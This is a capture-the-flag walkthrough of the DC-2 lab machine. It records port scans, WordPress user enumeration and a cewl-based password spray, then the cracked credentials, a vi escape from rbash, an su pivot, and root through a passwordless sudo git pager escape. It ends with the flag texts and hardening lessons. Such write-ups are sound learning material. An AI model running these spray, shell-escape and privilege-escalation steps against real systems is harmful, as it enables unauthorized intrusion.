@@ -1,0 +1,678 @@
+================================================================================
+ DC-2 (10.0.2.8) - AUTHORIZED MACHINE WALKTHROUGH
+================================================================================
+
+Target        : 10.0.2.8
+Hostname      : DC-2
+Attacker      : 10.0.2.3 (eth0, 10.0.2.0/24)
+Date          : 2026-11-30 (UTC)
+Scope         : all 65535 TCP ports + top-100 UDP, this single host only
+Authorization : owner-confirmed - this is my own machine / lab VM
+Constraints   : no DoS, no persistence, no destructive actions
+Output dir    : /home/shrdx/Documents/DC-2
+Depth         : thorough
+
+Tools used (versions):
+  nmap 7.991, wpscan 4.1.0 (DB 2026-11-30), cewl 6.2.1, gobuster 3.8.2,
+  nikto 2.6.1, ffuf 2.3.0, curl 8.22.0, paramiko 5.0.0, Python 3.14.8.
+
+A note on identification: the box calls itself DC-2 in its HTTP redirect and
+hostname. I did not use a public write-up to get any answer; every flag and
+credential below came out of this live session. Where I could not verify
+something I say UNVERIFIED.
+
+================================================================================
+ QUESTIONS / TASKS
+================================================================================
+None were supplied. The request was to document findings and any flags found.
+The target turned out to have five flag artifacts (four numbered plus a final
+root flag), so I documented all of them with exact sources.
+
+================================================================================
+ 1. FIRST CONTACT
+================================================================================
+I pinged first, but I did not trust ICMP on its own; I followed up with ARP
+and then an nmap -Pn scan regardless.
+
+  $ ping -c 3 -W 2 10.0.2.8
+  PING 10.0.2.8 (10.0.2.8) 56(84) bytes of data.
+  64 bytes from 10.0.2.8: icmp_seq=1 ttl=64 time=0.880 ms
+  64 bytes from 10.0.2.8: icmp_seq=2 ttl=64 time=0.521 ms
+  64 bytes from 10.0.2.8: icmp_seq=3 ttl=64 time=0.688 ms
+  --- 10.0.2.8 ping statistics ---
+  3 packets transmitted, 3 received, 0% packet loss
+
+  $ ip neigh show 10.0.2.8
+  10.0.2.8 dev eth0 lladdr 08:00:27:4a:cf:74 REACHABLE
+
+TTL 64 and a MAC starting 08:00:27 (Oracle VirtualBox OUI) told me this was a
+Linux VM on the same NAT segment. I assumed Linux from the TTL; nmap later
+confirmed it with an OS/CPE hint, and once I had a shell I verified it directly.
+
+================================================================================
+ 2. PORT SCANNING
+================================================================================
+Quick pass over the top 1000 TCP ports for fast feedback:
+
+  $ nmap -Pn -T4 --top-ports 1000 --open -oN evidence/ports_quick.txt 10.0.2.8
+  PORT   STATE SERVICE
+  80/tcp open  http
+  MAC Address: 08:00:27:4A:CF:74 (Oracle VirtualBox virtual NIC)
+  Not shown: 999 closed tcp ports (reset)
+
+Full TCP scan:
+
+  $ nmap -Pn -p- -T4 --open --min-rate 1500 -oN evidence/ports_full.txt 10.0.2.8
+  Not shown: 65533 closed tcp ports (reset)
+  PORT     STATE SERVICE
+  80/tcp   open  http
+  7744/tcp open  raqmon-pdu
+  MAC Address: 08:00:27:4A:CF:74 (Oracle VirtualBox virtual NIC)
+
+So the entire TCP surface is two ports: 80 and 7744. Everything else was
+closed (RST), not filtered, which means there is no host firewall silently
+dropping traffic - the box simply is not listening on anything else.
+
+UDP top-100:
+
+  $ nmap -Pn -sU --top-ports 100 --open -T4 --max-retries 2 --host-timeout 300s \
+      -oN evidence/udp_top100.txt 10.0.2.8
+  Warning: 10.0.2.8 giving up on port because retransmission cap hit (2).
+  All 100 scanned ports on 10.0.2.8 are in ignored states.
+  Not shown: 85 open|filtered udp ports (no-response), 15 closed udp ports (port-unreach)
+
+No UDP service was confirmed open. The 85 open|filtered results are the usual
+"no response" ambiguity and do not prove anything is listening. This rules out
+the easy wins (a responding DNS/SNMP/TFTP/NTP) but does not rule out a filtered
+UDP service. I marked UDP as inconclusive rather than claiming it clean.
+
+================================================================================
+ 3. SERVICE / VERSION DETECTION
+================================================================================
+  $ nmap -Pn -sV -sC -p80,7744 -oN evidence/services.txt 10.0.2.8
+
+  PORT     STATE SERVICE VERSION
+  80/tcp   open  http    Apache httpd 2.4.10 ((Debian))
+  |_http-title: Did not follow redirect to http://dc-2/
+  |_http-server-header: Apache/2.4.10 (Debian)
+  7744/tcp open  ssh     OpenSSH 6.7p1 Debian 5+deb8u7 (protocol 2.0)
+  | ssh-hostkey:
+  |   1024 52:51:7b:6e:70:a4:33:7a:d2:4b:e1:0b:5a:0f:9e:d7 (DSA)
+  |   2048 59:11:d8:af:38:51:8f:41:a7:44:b3:28:03:80:99:42 (RSA)
+  |   256 df:18:1d:74:26:ce:c1:4f:6f:2f:c1:26:54:31:51:91 (ECDSA)
+  |_  256 d9:38:5f:99:7c:0d:64:7e:1d:46:f6:e9:7c:c6:37:17 (ED25519)
+  Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Nmap guessed port 7744 as "raqmon-pdu"; the version probe corrected that to
+OpenSSH. The Apache title warning is important: the root URL 301-redirects to
+http://dc-2/, and because "dc-2" was not resolvable from my machine the title
+fetch failed. That is a name-resolution problem, not a broken web server.
+
+Fix without touching the system /etc/hosts (no sudo password available):
+
+  $ printf '127.0.0.1 localhost\n10.0.2.8 dc-2\n' > /tmp/dc2_hosts
+  $ unshare -rm sh -c 'mount --bind /tmp/dc2_hosts /etc/hosts; getent hosts dc-2'
+  10.0.2.8        dc-2
+
+For curl I used the equivalent, non-privileged approach:
+
+  $ curl --resolve dc-2:80:10.0.2.8 http://dc-2/
+
+The OS was later verified on the box: Debian GNU/Linux 8 (jessie),
+kernel 3.16.0-4-586 i686.
+
+================================================================================
+ 4. ENUMERATION BY SERVICE
+================================================================================
+
+4.1 HTTP - port 80 (Apache 2.4.10, WordPress)
+
+First request:
+
+  $ curl -sS -D - http://10.0.2.8/
+  HTTP/1.1 301 Moved Permanently
+  Server: Apache/2.4.10 (Debian)
+  Location: http://dc-2/
+  Content-Length: 0
+
+Following the redirect with the hostname supplied:
+
+  $ curl -sS -L --resolve dc-2:80:10.0.2.8 -D - http://dc-2/
+  HTTP/1.1 200 OK
+  Server: Apache/2.4.10 (Debian)
+  Link: <http://dc-2/index.php/wp-json/>; rel="https://api.w.org/"
+  Link: <http://dc-2/>; rel=shortlink
+  Content-Type: text/html; charset=UTF-8
+
+  <title>DC-2 &#8211; Just another WordPress site</title>
+
+The homepage source advertised:
+
+  <meta name="generator" content="WordPress 4.7.10" />
+  wp-content/themes/twentyseventeen
+
+The navigation links included a page called "Flag":
+
+  http://dc-2/index.php/flag/
+  http://dc-2/index.php/our-people/
+  http://dc-2/index.php/our-products/
+  http://dc-2/index.php/what-we-do/
+
+I fetched /index.php/flag/ unauthenticated and it returned 200. That is where
+flag 1 lives (see section 5). This was a deliberate content-enumeration step,
+not an exploit: the page is linked from the public menu.
+
+Standard WordPress paths:
+
+  /robots.txt         404
+  /wp-login.php       200
+  /readme.html        200
+  /license.txt        200
+  /xmlrpc.php         405 (GET not allowed; POST endpoint present)
+  /wp-json/           404
+  /index.php/wp-json/ 200 (the REST API works under index.php)
+
+The /wp-json/ 404 initially looked like the REST API was disabled. It was not;
+the site's permalink setup serves it at /index.php/wp-json/. wpscan later used
+that path to enumerate users.
+
+Directory brute force (gobuster 3.8.2, common.txt + php/txt/bak/zip):
+
+  $ gobuster dir -u http://10.0.2.8/ -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+      -H 'Host: dc-2' -x php,txt,bak,zip -t 30 -o evidence/gobuster_common.txt
+
+  .htaccess            (Status: 403)
+  .htpasswd            (Status: 403)
+  license.txt          (Status: 200) [Size: 19935]
+  index.php            (Status: 301) [--> http://dc-2/]
+  server-status        (Status: 403)
+  wp-content           (Status: 301)
+  wp-admin             (Status: 301)
+  wp-includes          (Status: 301)
+  wp-settings.php      (Status: 500)
+  wp-load.php          (Status: 200) [Size: 0]
+  wp-config.php        (Status: 200) [Size: 0]
+  wp-trackback.php     (Status: 200) [Size: 135]
+  wp-cron.php          (Status: 200) [Size: 0]
+  wp-blog-header.php   (Status: 200) [Size: 0]
+  wp-login.php         (Status: 200) [Size: 2165]
+  wp-signup.php        (Status: 302) [--> wp-login.php?action=register]
+  wp-mail.php          (Status: 403)
+  wp-links-opml.php    (Status: 200) [Size: 215]
+  xmlrpc.php           (Status: 405)
+
+Nothing sensitive there: wp-config.php returns an empty 200 (normal PHP
+behaviour, no source disclosure), and there were no .bak/.zip backups.
+
+Targeted probes for common leaks:
+
+  [200 0]   /wp-config.php
+  [404]     /wp-config.php.bak, /wp-config.php~, /.git/HEAD, /.svn/entries
+  [404]     /backup.zip, /db.sql, /phpinfo.php
+  [403]     /server-status, /.htaccess, /.htpasswd
+  [200 0]   /wp-content/plugins/, /wp-content/themes/ (empty index, no listing)
+
+nikto 2.6.1 (vhost dc-2):
+
+  $ nikto -host http://10.0.2.8 -vhost dc-2 -nointeractive -maxtime 120s \
+      -output evidence/nikto.txt
+
+  + Server: Apache/2.4.10 (Debian)
+  + Apache/2.4.10 appears to be outdated (current is at least 2.4.68).
+  + /wp-content/plugins/akismet/readme.txt: Akismet plugin present.
+  + /wp-includes/js/: Directory indexing found.
+  + /wp-content/themes/twentyseventeen/assets/images/: Directory indexing found.
+  + Suggested security header missing: content-security-policy,
+    strict-transport-security, x-content-type-options, referrer-policy,
+    permissions-policy.
+  + Cookie wordpress_test_cookie created without the httponly flag.
+
+Those are informational/low-impact. The outdated Apache and missing headers are
+real but were not needed for access. Directory indexing on static asset folders
+did not expose anything useful.
+
+wpscan 4.1.0 user enumeration:
+
+  $ wpscan --url http://dc-2/ --enumerate u --no-banner
+  [+] WordPress version 4.7.10 identified (Insecure, released on 2018-04-03).
+  [+] WordPress theme in use: twentyseventeen (version 1.2, 80% confidence)
+  [+] XML-RPC seems to be enabled: http://dc-2/xmlrpc.php
+  [+] The external WP-Cron seems to be enabled: http://dc-2/wp-cron.php
+  [+] Enumerating Users ...
+  [+] admin
+  [+] jerry
+  [+] tom
+  [i] 3 user(s) Identified.
+
+I also confirmed users manually through author-ID redirects:
+
+  author=1 -> http://dc-2/index.php/author/admin/
+  author=2 -> no redirect
+  author=3 -> http://dc-2/index.php/author/jerry/
+  author=4 -> no redirect
+  author=5 -> no redirect
+
+So: admin (id 1) and jerry (id 3) came from the manual author-ID loop. tom was
+found by wpscan's author-ID brute force / REST enumeration, not by my 1-5 loop,
+so I did not assign him an author ID. wpscan's REST path was
+/index.php/wp-json/wp/v2/users/?per_page=100&page=1.
+
+wpscan plugin/theme vulnerability enumeration was attempted but aborted:
+
+  Scan Aborted: An API token is required for vulnerable plugin/theme enumeration.
+
+So plugin CVE matching is UNVERIFIED. I did not have a wpscan API token, and I
+did not substitute an online database lookup. This did not matter for the path
+I used, but it is an honest gap.
+
+4.2 SSH - port 7744 (OpenSSH 6.7p1 Debian 5+deb8u7)
+
+Version and host keys came from the nmap -sV output above. The SSH config,
+read later as root, explained the access model:
+
+  Port 7744
+  Protocol 2
+  PermitRootLogin no
+  AllowUsers tom
+  PubkeyAuthentication yes
+  PasswordAuthentication is not explicitly disabled (default yes)
+  UsePAM yes
+
+"AllowUsers tom" is the key line: only tom may authenticate over SSH. That is
+why a direct SSH login as jerry failed even though jerry's system password was
+correct (proved later with su). This was not a bad password; it was an
+authorization restriction.
+
+Authentication tests (paramiko 5.0.0), including a wrong-password control:
+
+  [SUCCESS]      tom:parturient
+  [AUTH FAILED]  tom:wrongpassword-control (AuthenticationException)
+  [AUTH FAILED]  jerry:adipiscing (AuthenticationException)
+
+The wrong-password control rules out "the client accepts anything". The
+jerry failure is explained by AllowUsers tom, not by the password.
+
+================================================================================
+ 5. FLAGS / ANSWERS FOUND DURING ENUMERATION
+================================================================================
+Flag 1 - public web page, no login required.
+
+  Source : http://dc-2/index.php/flag/ (HTTP 200, unauthenticated)
+  Text   : "Flag 1: Your usual wordlists probably won't work, so instead, maybe
+            you just need to be cewl. More passwords is always better, but
+            sometimes you just can't win them all. Log in as one to see the
+            next flag. If you can't find it, log in as another."
+
+  Evidence: evidence/web_flag_page.html
+
+Flag 2 - WordPress page that only appears once authenticated.
+
+  How I found it: after logging in as jerry I listed pages in wp-admin
+  (edit.php?post_type=page) and saw a page titled "Flag 2" with id 21. The
+  public flag page did not link to it.
+  Source : http://dc-2/index.php/flag-2/ (authenticated as jerry)
+  Text   : "Flag 2: If you can't exploit WordPress and take a shortcut, there
+            is another way. Hope you found another entry point."
+
+  Evidence: evidence/flag2__index_php_flag_2_.html, evidence/wp_jerry_content_enum.log
+
+Flag 3 - tom's home directory.
+
+  Source : /home/tom/flag3.txt (read over SSH as tom, via less because tom is
+           in rbash and cat was not on his PATH)
+  Text   : "Poor old Tom is always running after Jerry. Perhaps he should su
+            for all the stress he causes."
+
+  Evidence: evidence/ssh_tom_flag3_less.log
+
+Flag 4 - jerry's home directory (world-readable).
+
+  Source : /home/jerry/flag4.txt (read as root; -rw-r--r-- jerry jerry)
+  Text   : "Good to see that you've made it this far - but you're not home yet.
+            You still need to get the final flag (the only flag that really
+            counts!!!). No hints here - you're on your own now. :-)
+            Go on - git outta here!!!!"
+
+  Evidence: evidence/flag4_cleanup.log, evidence/sshd_config_check.log
+
+Final flag - root only.
+
+  Source : /root/final-flag.txt (read as root after the sudo git pager escape)
+  Text   : ASCII-art "Well done" banner, then:
+           "Congratulatons!!!
+            A special thanks to all those who sent me tweets and provided me
+            with feedback - it's all greatly appreciated.
+            If you enjoyed this CTF, send me a tweet via @DCAU7."
+
+  Evidence: evidence/ssh_privesc_git_final.log, evidence/root_enum.log
+
+(The typo "Congratulatons" is in the original file, not mine.)
+
+================================================================================
+ 6. CREDENTIALS AND INITIAL ACCESS
+================================================================================
+Flag 1 told me to use cewl and to "log in as one ... log in as another". I took
+that literally.
+
+Step 1 - build the wordlist from the site itself:
+
+  $ cewl -d 2 -m 3 -w evidence/cewl_raw.txt http://dc-2/
+  $ wc -l evidence/cewl_raw.txt
+  238 evidence/cewl_raw.txt
+
+Step 2 - spray the 238 words at the two non-admin accounts through wp-login:
+
+  $ wpscan --url http://dc-2/ --usernames jerry,tom \
+      --passwords evidence/cewl_raw.txt --password-attack wp-login --max-threads 4
+
+  [SUCCESS] - jerry / adipiscing
+  [SUCCESS] - tom / parturient
+  [!] Valid Combinations Found:
+   | Username: jerry, Password: adipiscing
+   | Username: tom, Password: parturient
+
+This worked because both passwords were ordinary words present in the site's
+own page text, and stock WordPress has no login rate limiting or lockout.
+
+Step 3 - WordPress login as jerry.
+
+Curl's cookie jar kept bouncing me back to wp-login.php with reauth=1 even
+though the login POST returned 302 and set a wordpress_logged_in cookie. Rather
+than fight it I switched to Python requests with an explicit Host header, which
+handled the session correctly:
+
+  $ python3 evidence/wp_login.py jerry adipiscing
+  GET login: 200 cookies: ['wordpress_test_cookie']
+  POST login: 302 -> http://dc-2/wp-admin/
+  GET /wp-admin/: 200 len 38761
+  Dashboard text: "Dashboard < DC-2 - WordPress ... G'day, Jerry Mouse ..."
+
+As jerry I enumerated wp-admin pages and found "Flag 2" (id 21). I fetched it
+at /index.php/flag-2/ with the same authenticated session.
+
+Step 4 - SSH as tom (the only SSH-allowed user):
+
+  tom@DC-2:~$ (login shell is /bin/rbash)
+  $ echo $PATH
+  /home/tom/usr/bin
+  $ ls -la usr/bin
+  less -> /usr/bin/less
+  ls   -> /bin/ls
+  scp  -> /usr/bin/scp
+  vi   -> /usr/bin/vi
+
+tom is in a restricted bash. `cat`, `id`, `su`, `sudo` are all "command not
+found" because his PATH only contains those four symlinks, and rbash blocks
+paths containing "/". I read flag3 with `less flag3.txt` and then escaped the
+restricted shell with vi:
+
+  $ vi
+  :set shell=/bin/bash
+  :shell
+
+That gave an unrestricted bash, but it inherited tom's restricted PATH, so I
+fixed PATH manually:
+
+  $ export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+  $ id
+  uid=1001(tom) gid=1001(tom) groups=1001(tom)
+
+Step 5 - become jerry. SSH as jerry is blocked by AllowUsers tom, but su works:
+
+  tom@DC-2:~$ su jerry
+  Password: adipiscing
+  jerry@DC-2:/home/tom$ id
+  uid=1002(jerry) gid=1002(jerry) groups=1002(jerry)
+
+Note: jerry's system password is the same as the WordPress password. Password
+reuse is what made the pivot possible. The direct SSH attempt failed only
+because of AllowUsers, which is why the wrong-password control mattered.
+
+================================================================================
+ 7. LOCAL ENUMERATION AND PRIVILEGE ESCALATION
+================================================================================
+As tom (after the rbash escape) and then jerry, I checked the usual local
+things. The important finding was jerry's sudo rule:
+
+  jerry@DC-2:/home/tom$ sudo -l
+  Matching Defaults entries for jerry on DC-2:
+      env_reset, mail_badpass,
+      secure_path=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+  User jerry may run the following commands on DC-2:
+      (root) NOPASSWD: /usr/bin/git
+
+  $ git --version
+  git version 2.1.4
+
+A passwordless sudo rule for git is a classic GTFOBins pager escape. I used the
+help pager, which runs as root, then dropped to a shell from inside less:
+
+  jerry@DC-2:/home/tom$ sudo /usr/bin/git -p help config
+  (git help page opens in less)
+  !/bin/sh
+  # id
+  uid=0(root) gid=0(root) groups=0(root)
+  # hostname
+  DC-2
+
+I then read the root flag directly:
+
+  # cat /root/final-flag.txt
+  ... ASCII "Well done" banner ...
+  Congratulatons!!!
+  ...
+
+Local facts gathered as root:
+
+  OS      : Debian GNU/Linux 8 (jessie)
+  Kernel  : Linux DC-2 3.16.0-4-586 #1 Debian 3.16.51-3 (2017-12-13) i686
+  Users   : tom  (uid 1001, /bin/rbash)
+            jerry(uid 1002, /bin/bash)
+  sudoers : root ALL=(ALL:ALL) ALL
+            %sudo ALL=(ALL:ALL) ALL
+            jerry ALL = (root) NOPASSWD: /usr/bin/git
+  SUID    : gpasswd, newgrp, sudo, chfn, chsh, passwd, procmail, at,
+            ssh-keysign, dbus-daemon-launch-helper, eject, dmcrypt-get-device,
+            exim4, umount, mount, su
+            (all standard Debian 8; nothing unusual stood out)
+  Sockets : 127.0.0.1:25 (exim4), 127.0.0.1:3306 (mysqld), *:7744 (sshd),
+            *:80 (apache2)
+
+The MySQL and Exim listeners are loopback-only, so they were not reachable
+from my position and I did not touch them. That is worth stating: the external
+surface really was just 80 and 7744.
+
+I also noticed /home/jerry/flag4.txt is world-readable (-rw-r--r--). It is a
+hint file, not the final secret, but any local user could read it.
+
+Cleanup: the vi escape created /home/tom/.swp. I removed it as root:
+
+  # rm -f /home/tom/.swp
+  # ls -la /home/tom
+  (no .swp present afterwards)
+
+What I could not clean: the shell history files on the target picked up the
+commands from my interactive sessions (.bash_history entries for tom and
+jerry). I left them alone rather than risk deleting legitimate history; they
+are a record of the test, not a persistent mechanism. No accounts, keys,
+services, cron jobs, or files were added.
+
+================================================================================
+ 8. FINAL ANSWER KEY
+================================================================================
+No room questions were supplied, so this maps each flag artifact to its answer
+and source.
+
+  +---------+--------------------------------------------------------------+
+  | Item    | Answer / source                                              |
+  +---------+--------------------------------------------------------------+
+  | Flag 1  | "Your usual wordlists probably won't work ... be cewl ..."   |
+  |         | http://dc-2/index.php/flag/ (public)                         |
+  | Flag 2  | "If you can't exploit WordPress and take a shortcut, there   |
+  |         | is another way. Hope you found another entry point."         |
+  |         | http://dc-2/index.php/flag-2/ (auth as jerry; page id 21)    |
+  | Flag 3  | "Poor old Tom is always running after Jerry. Perhaps he      |
+  |         | should su for all the stress he causes."                     |
+  |         | /home/tom/flag3.txt (SSH tom)                                |
+  | Flag 4  | "Good to see that you've made it this far - but you're not   |
+  |         | home yet ... Go on - git outta here!!!!"                     |
+  |         | /home/jerry/flag4.txt (world-readable)                       |
+  | Final   | ASCII "Well done" + "Congratulatons!!! ... @DCAU7"           |
+  |         | /root/final-flag.txt (root)                                  |
+  +---------+--------------------------------------------------------------+
+
+Credentials recovered (all live-verified):
+  WordPress : jerry / adipiscing
+  WordPress : tom   / parturient
+  System    : tom   / parturient   (SSH, port 7744)
+  System    : jerry / adipiscing   (su from tom; SSH blocked by AllowUsers)
+
+================================================================================
+ 9. VULNERABILITIES / WEAKNESSES USED
+================================================================================
+1. Weak, predictable passwords derived from site content. Both WordPress
+   accounts used dictionary words that cewl pulled straight off the site. This
+   was the initial-access weakness.
+
+2. Username enumeration. Author-ID redirects and the REST API exposed admin,
+   jerry and tom. That gave the spray a target list.
+
+3. No login rate limiting / lockout on wp-login.php. 238 candidates across two
+   users completed in about 23 seconds without any blocking.
+
+4. Password reuse between the web application and the operating system.
+   jerry's WordPress password was also jerry's system password, which enabled
+   the su pivot after tom was compromised.
+
+5. Restricted-shell escape via vi. tom's rbash was escapable because vi was on
+   his allowed PATH; :set shell=/bin/bash followed by :shell gave an
+   unrestricted shell.
+
+6. Passwordless sudo for git (GTFOBins). jerry could run /usr/bin/git as root
+   without a password. The git help pager runs as root and !/bin/sh escapes to
+   a root shell.
+
+7. Outdated platform (informational, not used): WordPress 4.7.10, Apache
+   2.4.10, OpenSSH 6.7p1, Debian 8 jessie, kernel 3.16. All are long EOL.
+   Missing security headers and directory indexing were noted but not needed.
+
+8. Design detail, not a bug: sshd AllowUsers tom limited SSH to tom. That
+   actually slowed the pivot down and forced the su route, but it did not stop
+   it because of the password reuse in item 4.
+
+================================================================================
+ 10. DEAD ENDS / WHAT DID NOT WORK
+================================================================================
+- /wp-json/ and /wp-json/wp/v2/users returned 404 at the site root. I initially
+  thought the REST API was disabled. It was not; it lives under
+  /index.php/wp-json/. wpscan used that path successfully.
+
+- Direct SSH as jerry with the correct system password failed. This looked like
+  a bad password at first. Reading sshd_config showed AllowUsers tom, so the
+  password was fine and SSH was simply refusing jerry. I proved the password
+  with su.
+
+- Curl cookie handling for the WordPress login looped back to
+  wp-login.php?reauth=1 even though the POST returned 302 and set the
+  logged_in cookie. I switched to Python requests with an explicit Host header
+  and it worked first try. This was a client/tooling quirk, not a target issue.
+
+- wpscan vulnerable plugin/theme enumeration aborted because it requires an
+  API token. UNVERIFIED: I did not determine which plugin CVEs applied. I did
+  not need them, but the gap is real.
+
+- gobuster found only standard WordPress files. No wp-config backup, no .git,
+  no database dump, no upload directory listing.
+
+- UDP top-100 was inconclusive (85 open|filtered, 15 closed, zero confirmed
+  open). I am not claiming the UDP surface is clean.
+
+- My first guess for the root flag filename (/root/flag4.txt) was wrong; the
+  actual file is /root/final-flag.txt. The ls output corrected me.
+
+- nikto reported "valid response with junk HTTP methods" (item 999967). That
+  is a known nikto heuristic and I did not treat it as a finding.
+
+- The nmap ssh-auth-methods script returned no script output on this target.
+  The authentication behaviour was established with real login attempts and
+  the sshd_config instead, so nothing depended on that script.
+
+================================================================================
+ 11. WHAT I LEARNED
+================================================================================
+The box is a clean example of chaining low-severity issues instead of one big
+CVE. Nothing here was remotely exploitable in the classic sense: the way in was
+"the site's own words are the password list" plus "the web password is also the
+system password". The technical steps were simple; the discipline was in
+reading the hints literally (cewl, "log in as another", "su", "git outta
+here") and verifying each one against the live box.
+
+Two operator lessons stood out. First, a failed SSH login is not proof of a bad
+password - check the authorization config before burning time on brute force.
+Second, restricted shells are only as strong as the binaries left on PATH; vi
+and less are effectively shell escapes.
+
+The privesc was a textbook GTFOBins case: NOPASSWD sudo on a binary that can
+spawn a pager is equivalent to root. Modern hardening would be a much shorter
+list than the one above: unique passwords, MFA or rate limiting on wp-login,
+no password reuse between app and OS accounts, a real restricted shell without
+vi/less, and no NOPASSWD sudo rules for general-purpose tools.
+
+================================================================================
+ 12. EVIDENCE / FILE INDEX
+================================================================================
+All paths are under /home/shrdx/Documents/DC-2/.
+
+  session_log.txt              date, target, attacker, tool versions
+  ping.txt                     ping + ARP
+  ports_quick.txt              top-1000 TCP scan
+  ports_full.txt               full 65535 TCP scan
+  udp_top100.txt               top-100 UDP scan
+  services.txt                 nmap -sV -sC on 80,7744
+  ssh_auth_methods.txt         nmap ssh-auth-methods attempt (no output)
+  ssh_auth_control.log         valid / wrong-password / jerry control tests
+  sshd_config_check.log        sshd_config, passwd entries, flag4 read
+
+  web_headers.txt              initial 301 headers
+  web_index_headers.txt        200 headers after Host fix
+  web_index.html               homepage source
+  web_flag_page.html           flag 1 page (unauthenticated)
+  web_wp-login.php.out         login page
+  web_readme.html.out          WordPress readme
+  web_license.txt.out          license
+  web_xmlrpc.php.out           xmlrpc GET response
+  web_misconfig_probes.txt     backup/config/leak probes
+  gobuster_common.txt          directory brute force
+  nikto.txt                    nikto findings
+  wpscan_users.txt             user enumeration
+  wpscan_bruteforce.txt        credential spray results
+  wpscan_plugins_themes.txt    aborted (API token required)
+  user_enum_authors.txt        author-ID redirects
+  cewl_raw.txt                 238-word site wordlist
+
+  wp_login.py                  requests-based WP login helper
+  wp_login_jerry.log           login transcript
+  wp_admin_jerry.html          authenticated dashboard
+  wp_jerry_content_enum.log    post/page enumeration, found Flag 2 id 21
+  flag_page_jerry.html         flag page viewed as jerry
+  flag2_extract.log            flag 2 extraction
+  flag2__index_php_flag_2_.html  saved Flag 2 page
+  flags_extracted.txt          exact flag texts + sources
+
+  ssh_run.py                   paramiko command runner
+  ssh_tom_landing.log          tom login, rbash discovery
+  ssh_tom_path.log             tom PATH and allowed binaries
+  ssh_tom_flag3_less.log       flag3 read via less
+  ssh_escape_su.log            vi rbash escape + su jerry
+  ssh_escape_su.py             script for the above
+  ssh_privesc_git.py           full tom -> jerry -> root chain
+  ssh_privesc_git.log          first privesc run (wrong flag filename)
+  ssh_privesc_git_final.log    root shell + final flag
+  root_enum.py / root_enum.log OS, users, sudoers, SUID, sockets
+  flag4_cleanup.py / .log      flag4 read, .swp cleanup
+
+  jerry.cookies                curl cookie jar (kept for the record)
+
+================================================================================
+ END
+================================================================================
